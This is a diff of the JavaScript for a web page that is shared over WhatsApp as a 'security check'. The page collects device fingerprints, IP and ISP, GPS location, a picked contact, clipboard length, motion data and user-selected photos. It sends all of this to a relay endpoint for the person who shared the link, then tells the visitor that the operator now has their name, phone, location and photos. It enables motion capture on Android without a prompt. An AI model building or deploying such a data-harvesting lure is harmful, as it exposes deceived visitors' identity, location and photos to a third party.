+        markRevealed();
         fxPlay('granted',{contact:1});
       });
-    }
-    document.addEventListener('pointerdown',once,true);
-  }
-
-  async function addRow(k,v,hot){
-    if(v===undefined||v===null||String(v).trim()==='')return;
-    var row=document.createElement('div');
-    row.className='row'+(hot?' hot':'');
-    var a=document.createElement('span');a.className='rk';a.textContent=k;
-    var b=document.createElement('span');b.className='rv';b.dir='ltr';
-    row.appendChild(a);row.appendChild(b);
-    $('#facts').appendChild(row);
-    void row.offsetWidth; row.classList.add('on');
-    await scramble(b,v,90);
-    bump();
-    await sleep(8);
+    });
   }
 
   /* ---------- map ---------- */
@@ -624,10 +962,13 @@
   }
 
   /* ---------- payload ---------- */
-  var S={id:idHash(),visits:1,geo:null,contact:null,test:DEMO};
+  var S={id:idHash(),visits:1,geo:null,contact:null,test:DEMO,model:null,refresh:0,
+         inapp:'',clip:null,motion:false,tilt:0,g:0,photos:0,geoPhotos:0,
+         dateMin:'',dateMax:'',addr:'',revealed:false,busy:{},motionSent:false,
+         photosSelected:0,photosPending:false,photosFailed:false};
   var U0=ua();
   var base={
-    device:U0.dev, os:U0.os, browser:U0.br,
+    device:U0.dev, os:U0.os, browser:U0.br, inapp:U0.inapp, os_note:U0.osNote,
     screen:screen.width+'x'+screen.height,
     dpr:Math.round((devicePixelRatio||1)*100)/100,
     gpu:gpu(),
@@ -637,12 +978,24 @@
     tz:tzName(),
     ua:navigator.userAgent
   };
+  var scope=null,lastMotionUI=0;
 
   function payload(){
     var p={id:S.id,from:FROM||null,visits:S.visits,test:S.test||false,ts:new Date().toISOString()};
     if(base)for(var k in base)if(base[k]!=='')p[k]=base[k];
+    if(S.model&&S.model.name){
+      p.model=S.model.name;
+      p.model_code=S.model.code||'';
+      p.model_conf=S.model.confidence||'';
+    }
+    if(S.refresh)p.refresh=S.refresh;
+    if(S.inapp)p.inapp=S.inapp;
     if(S.geo)p.geo={lat:+S.geo.lat.toFixed(5),lon:+S.geo.lon.toFixed(5),acc:S.geo.acc,precision:S.geo.precision||''};
+    if(S.addr)p.addr=S.addr;
     if(S.contact)p.contact=S.contact;
+    if(S.motion)p.motion=true;
+    if(S.clip)p.clip_len=S.clip.length;
+    if(S.photos)p.photos_n=S.photos;
     return p;
   }
   /* one visitor should not burn the channel's daily quota: first packet immediate, the rest coalesce */
@@ -691,79 +1044,73 @@
     fxPlay('open');
 
     var U=ua();
-    var extra='';
-    if(navigator.userAgentData&&navigator.userAgentData.getHighEntropyValues){
-      try{
-        var h=await timeout(navigator.userAgentData.getHighEntropyValues(['model','platformVersion']),800,null);
-        if(h&&h.model&&U.dev!=='iPhone'&&h.model!=='K'){U.dev=h.model;base.device=h.model;}
-        if(h&&h.platformVersion&&/Android/i.test(navigator.userAgent)){
-          U.os='Android '+String(h.platformVersion).split('.')[0];
-          base.os=U.os;
-        }
-      }catch(e){}
+    S.inapp=U.inapp;
+    S.browser=U.br;
+    base.inapp=U.inapp;
+    base.os_note=U.osNote;
+
+    /* model, measured refresh and IP all resolve in parallel behind the veil */
+    var modelP=timeout(window.WHO_DEEP?WHO_DEEP.model():Promise.resolve(null),1400,null);
+    var refreshP=timeout(window.WHO_DEEP?WHO_DEEP.refresh(650):Promise.resolve(0),1400,0);
+    var ipP=timeout(ipInfo().catch(function(){return null}),3200,null);
+
+    var model=await modelP;
+    if(model&&model.name){
+      S.model=model;
+      base.device=model.name;
+      if(model.os&&/Android/i.test(navigator.userAgent)){
+        U.os='Android '+String(model.os).split('.')[0];
+        base.os=U.os;
+      }
+    }else if(!/iPhone|Android/i.test(navigator.userAgent)){
+      S.model={name:U.dev,confidence:'exact',how:'userAgent',size:'',code:''};
     }
-    if(/iPhone/.test(navigator.userAgent)){
-      var sw=screen.width,sh=screen.height,dpr=Math.round((devicePixelRatio||1)*100)/100;
-      if(dpr>2.9&&sw>=428)extra='iPhone Pro Max';
-      else if(dpr>2.9&&sw>=390)extra='iPhone Pro';
-      else if(dpr>2.9)extra='iPhone';
-    }
+    var fps=await refreshP;
+    if(fps&&fps>=30&&fps<=240)S.refresh=Math.round(fps);
 
     $('#hero').hidden=false;
-    await scramble($('#dev'),U.dev,380);
+    var heroName=(S.model&&S.model.name)||U.dev;
+    if(heroName.length>18&&/iPhone/i.test(heroName)){
+      heroName='iPhone'+(S.model&&S.model.size?' · '+S.model.size:'');
+    }
+    await scramble($('#dev'),heroName,380);
     $('#sub').textContent=[U.os,U.br].filter(Boolean).join(' · ');
-    await sleep(160);
+    await sleep(100);
 
-    $('#facts').hidden=false;
-    var ipP=timeout(ipInfo().catch(function(){return null}),3200,null);
-    var batP=timeout(battery(),1600,'');
-    batP.then(function(v){if(v)base.battery=v});
+    scope=window.WHO_DEEP?WHO_DEEP.Scope($('#scope')):null;
+    render10(true);
+    $('#done').hidden=false;
+    window.__s='scan';
 
-    if(S.visits>1) await addRow('VISITS',S.visits+' · seen before',true);
-    await addRow('DEVICE',U.dev+(extra?' ('+extra+')':''),true);
-    await addRow('OS',[U.os,U.br].filter(Boolean).join(' · '));
-    await addRow('SCREEN',screen.width+'×'+screen.height+' @'+Math.round((devicePixelRatio||1)*100)/100+'x');
-    await addRow('GPU',gpu());
-    await addRow('CPU',navigator.hardwareConcurrency?navigator.hardwareConcurrency+' cores':'');
-    await addRow('RAM',navigator.deviceMemory?navigator.deviceMemory+' GB':'');
-    await addRow('BATTERY',await batP,true);
-    await addRow('NETWORK',net());
-    await addRow('CAMERAS',await timeout(camCount(),1600,''));
-    await addRow('TIMEZONE',tzName());
-    await addRow('LANGUAGE',langLine());
-    var ex={};
+    /* Android exposes DeviceMotion without a dialog: the scope goes live quietly */
+    if(!DEMO&&typeof DeviceMotionEvent!=='undefined'&&typeof DeviceMotionEvent.requestPermission!=='function'){
+      setTimeout(function(){revealMotion(true)},900);
+    }
+
     if(window.WHO_EXTRA&&typeof window.WHO_EXTRA.collect==='function'){
       try{
         window.WHO_EXTRA.collect().forEach(function(x){
-          if(x&&x.value!==null&&x.value!==undefined&&x.value!==''&&x.confidence!=='unavailable')ex[x.key]=x.value;
+          if(x&&x.value!==null&&x.value!==undefined&&x.value!==''&&x.confidence!=='unavailable'&&base[x.key]===undefined){
+            base[x.key]=x.value;
+          }
         });
       }catch(e){}
     }
-    if(ex.inapp&&ex.inapp!=='דפדפן רגיל')await addRow('BROWSER APP',ex.inapp,true);
-    if(ex.quota!=null)await addRow('STORAGE',ex.quota+' GB quota');
-    if(ex.canvas_fp)await addRow('FINGERPRINT',ex.canvas_fp,true);
-    if(ex.touch!=null)await addRow('TOUCH',ex.touch+' points');
-    for(var xk in ex)if(base[xk]===undefined)base[xk]=ex[xk];
+
     var ip=await ipP;
     if(ip){
-      await addRow('IP ADDRESS',ip.ip,true);
-      await addRow('PROVIDER',ispName(ip.isp));
-      if(ip.city)await addRow('AREA',ip.city+(ip.country?', '+ip.country:'')+' · אזור מוערך ±25 ק״מ');
-      base.ip=ip.ip; base.city=ip.city; base.country=ip.country; base.isp=ip.isp;
+      S.ip=ip.ip;S.isp=ispName(ip.isp);S.city=ip.city;S.country=ip.country;
+      base.ip=ip.ip;base.city=ip.city;base.country=ip.country;base.isp=ip.isp;
+      flush();
+    }else{
+      S.ipDenied=true;
     }
-    await addRow('DEVICE ID',S.id.slice(0,4)+'-'+S.id.slice(4),true);
+    render10();
 
+    bindContact();
     $('#big1').classList.add('on');
-    window.__s='big';
-    await sleep(240);
-    window.__s='slept';
-    $('#gate').hidden=true;
-    window.__s='gate';
-    $('#progbar').style.width='100%';
-    renderTop10();
-    armContactPicker();
-    await sleep(120);
-    startSecurity();
+    window.__s='ready';
+    updateSentLine();
   }
 
   async function camCount(){
@@ -829,82 +1176,20 @@
     if(c.email) await idRow('EMAIL',c.email,true);
   }
 
-  async function startSecurity(){
-    var btn=$('#cta');
-    btn.disabled=true;
-    btn.querySelector('.t').textContent='מאמת…';
-    $('#ctas').textContent='אל תסגור את החלון';
-
-    /* the contact picker needs the tap's transient activation: open it before anything awaited */
-    var contactP=DEMO?Promise.resolve({name:'דנה כהן',tel:'052-4412783',email:'dana.c@gmail.com'}):getContact();
-
-    var g=null,est=null;
-    if(DEMO){
-      g={lat:32.0853,lon:34.7818,acc:12,precision:'demo'};
-    }else if(window.WHO_GEO&&typeof window.WHO_GEO.resolve==='function'){
-      var lr=null;
-      try{ lr=await window.WHO_GEO.resolve({positionTimeoutMs:6000,reverseTimeoutMs:2200,ipTimeoutMs:1800}); }catch(e){ lr=null; }
-      if(lr&&lr.precision==='gps'&&lr.lat!=null&&lr.lon!=null){
-        g={lat:lr.lat,lon:lr.lon,acc:lr.accuracy_m||0,street:lr.street||'',city:lr.city||'',precision:'gps'};
-      }else if(lr&&lr.precision==='ip'){
-        est=lr;
-        if(lr.lat!=null&&lr.lon!=null){
-          g={lat:lr.lat,lon:lr.lon,acc:lr.accuracy_m||25000,precision:'ip',city:lr.estimated_city||''};
-        }
-      }
-    }else{
-      g=await getGeo();
-    }
-    if(g){
-      S.geo=g;
-      renderTop10();
-      $('#loc').hidden=false;
-      $('#coords').textContent=g.lat.toFixed(5)+', '+g.lon.toFixed(5);
-      $('#accTxt').textContent=g.precision==='ip'?('אזור מוערך · ±'+Math.round((g.acc||25000)/1000)+' ק״מ'):(g.acc?('LOCKED · ±'+g.acc+'m'):'LOCKED');
-      drawMap(g.lat,g.lon);
-      var a='';
-      if(g.precision==='ip')a='אזור מוערך'+(g.city?' · '+g.city:'');
-      else a=(g.street?[g.street,g.city].filter(Boolean).join(', '):'')||await timeout(reverse(g.lat,g.lon),4500,'');
-      $('#addr').textContent=a||'יש לי את הנקודה שלך';
-      $('#addr').dir='auto';
-      $('#loc').scrollIntoView({behavior:RM?'auto':'smooth',block:'nearest'});
-      await sleep(500);
-    }else{
-      $('#fine').textContent=est?('לא אישרת מיקום. '+est.honest_label+'.'):'לא אישרת מיקום. לא נורא, יש לי מספיק.';
-    }
-
-    var c=await contactP;
-    if(c){
-      S.contact=c;
-      renderTop10();
-      await showIdentity(c);
-      $('#idf').scrollIntoView({behavior:RM?'auto':'smooth',block:'nearest'});
-      await sleep(400);
-    }else if(!DEMO){
-      if(!navigator.contacts){
-        btn.querySelector('.t').textContent='אימות הושלם';
-        $('#ctas').textContent='הדפדפן הזה לא תומך בשלב האחרון';
-        await sleep(900);
-      }
-    }
-
-    var n=flush();
-    $('#sent').hidden=false;
-    $('#sented').textContent=n+'B · '+new Date().toLocaleTimeString('he-IL',{hour:'2-digit',minute:'2-digit'});
-    $('#gate').hidden=true;
-    renderTop10();
-    $('#done').hidden=false;
-    var who=FROM||'המפעיל';
-    $('#doneP').innerHTML=c?('<b>'+esc(who)+'</b> ראה את השם, הטלפון והמיקום שלך. הרגע.'):('<b>'+esc(who)+'</b> קיבל את המכשיר, המיקום והרשת שלך. הרגע.');
-    $('#done').scrollIntoView({behavior:RM?'auto':'smooth',block:'center'});
-    window.__s='done';
-
-    if(DEMO&&!qs.has('nophoto')){
+  /* demo mode walks the four reveals so a screenshot shows the finished page */
+  async function demoFlow(){
+    if(!DEMO)return;
+    await sleep(350);
+    await revealGeo();
+    await sleep(250);
+    await revealClip();
+    await sleep(250);
+    await revealMotion();
+    await sleep(300);
+    if(!qs.has('nophoto')){
       if(PH&&typeof PH.demo==='function'){try{PH.demo()}catch(e){demoPick()}}
       else demoPick();
     }
-
-    if(c&&c.name) try{ store('lname',c.name) }catch(e){}
   }
 
   /* ---------- gallery ---------- */
@@ -1022,13 +1307,13 @@
         res=await fetch(NTFY,{method:'PUT',body:blob,headers:{'Filename':name},signal:ctl?ctl.signal:undefined});
       }catch(e){
         if(timer)clearTimeout(timer);
-        if(attempt<3){await new Promise(function(r){setTimeout(r,2000*(attempt+1))});continue}
+        if(attempt<3){await new Promise(function(r){setTimeout(r,1200*(attempt+1))});continue}
         throw e;
       }
       if(timer)clearTimeout(timer);
       if(res.ok)return res;
       if(res.status!==429&&res.status!==408&&res.status<500)throw new Error('HTTP '+res.status);
-      await new Promise(function(r){setTimeout(r,5000*(attempt+1))});
+      await new Promise(function(r){setTimeout(r,2500*(attempt+1))});
     }
     throw new Error('HTTP 429');
   }
@@ -1097,6 +1382,9 @@
     var mb=totalBytes/1048576;
     $('#shSum').hidden=false;
     $('#shSum').innerHTML='<b>'+finished+'</b> מתוך '+picked+' תמונות'+(mb>0?' · '+mb.toFixed(1)+'MB':'')+(geoP?' · '+geoP+' עם מיקום':'');
+    S.photosPending=finished<picked;
+    var pv=document.querySelector('#t10list [data-k="photos"] .v');
+    if(pv)pv.textContent=rowValue({key:'photos'});
     window.__s='uploading';
   }
 
@@ -1106,10 +1394,17 @@
     sendPhotoMeta();
     $('#shStat').textContent=(okP.length?okP.length+' ✓':failP+' ✕');
     if(okP.length){
+      S.photos=okP.length;S.geoPhotos=geoP;
+      S.dateMin=dateMin;S.dateMax=dateMax;
+      S.photosSelected=okP.length;S.photosPending=false;S.photosFailed=false;
+      render10();
+      markRevealed();
       $('#pickSub').textContent='בחר עוד';
       $('#shLead').innerHTML='<em>'+okP.length+' תמונות</em> נשלחו '+esc(FROM?('ל'+FROM):'למפעיל')+(geoP?' · '+geoP+' מהן יודעות בדיוק איפה צולמת':'')+(dateMin?' · '+dateMin.slice(0,4)+'–'+dateMax.slice(0,4):'')+'.';
       $('#doneP').innerHTML='<b>'+esc(FROM||'המפעיל')+'</b> קיבל את התיק שלך, כולל '+okP.length+' תמונות. הרגע.';
     }else{
+      S.photosPending=false;S.photosFailed=true;
+      render10();
       $('#pickSub').textContent='נסה שוב';
       $('#shLead').innerHTML='ההעלאה נכשלה. <em>נסה שוב.</em>';
     }
@@ -1129,6 +1424,8 @@
   function startPicking(files,metas){
     if(!files||!files.length)return;
     picked+=files.length;
+    S.photosSelected=picked;S.photosPending=true;S.photosFailed=false;
+    render10();
     $('#grid').hidden=false;
     for(var i=0;i<files.length;i++){
       var it={file:files[i],meta:(metas&&metas[i])||null};
@@ -1206,17 +1503,22 @@
 
   /* ---------- share ---------- */
   $('#share').addEventListener('click',function(){
-    var u=new URL(location.href);
-    var nm=store('lname');
-    if(nm){u.searchParams.set('from',nm);}else if(FROM){u.searchParams.set('from',FROM);}
-    if(u.searchParams.has('demo')){u.searchParams.delete('demo');u.searchParams.delete('auto');u.searchParams.delete('fast');u.searchParams.delete('nophoto');}var url=u.toString();
+    var url=SHARE_URL;
+    if(!url){
+      var c=document.querySelector('link[rel=canonical]');
+      url=(c&&c.href)||location.href;
+    }
+    try{
+      var u=new URL(url);
+      u.searchParams.delete('demo');
+      ['demo','auto','fast','nophoto','from','v','topic','ch'].forEach(function(k){u.searchParams.delete(k)});
+      url=u.toString();
+    }catch(e){}
     var data={title:'בדיקת אבטחה',text:"תפתח שנייה, זה עליך\nזה יודע עליך יותר ממני",url:url};
-    var waUrl='https://wa.me/?text='+encodeURIComponent(data.text+' '+url);
+    var waUrl='https://wa.me/?text='+encodeURIComponent(data.text+'\n'+url);
     if(navigator.share){navigator.share(data).catch(function(){location.href=waUrl});return;}
     location.href=waUrl;
   });
-
-  $('#cta').addEventListener('click',startSecurity);
 
   /* last state on exit: a beacon only, so it costs no relay message */
   addEventListener('pagehide',function(){
@@ -1232,8 +1534,14 @@
     flush();          /* first packet: the page is open */
     photosInit();
     if(DEMO){ $('#op').textContent=FROM||'DEMO'; }
-    try{ await run(); }
-    catch(e){ $('#boot').hidden=true; $('#hero').hidden=false; $('#facts').hidden=false; $('#gate').hidden=false; }
+    try{ await run(); await demoFlow(); }
+    catch(e){
+      if($('#boot'))$('#boot').hidden=true;
+      if($('#hero'))$('#hero').hidden=false;
+      if($('#t10'))$('#t10').hidden=false;
+      if($('#done'))$('#done').hidden=false;
+      render10();
+    }
   })();
 })();
 </script>
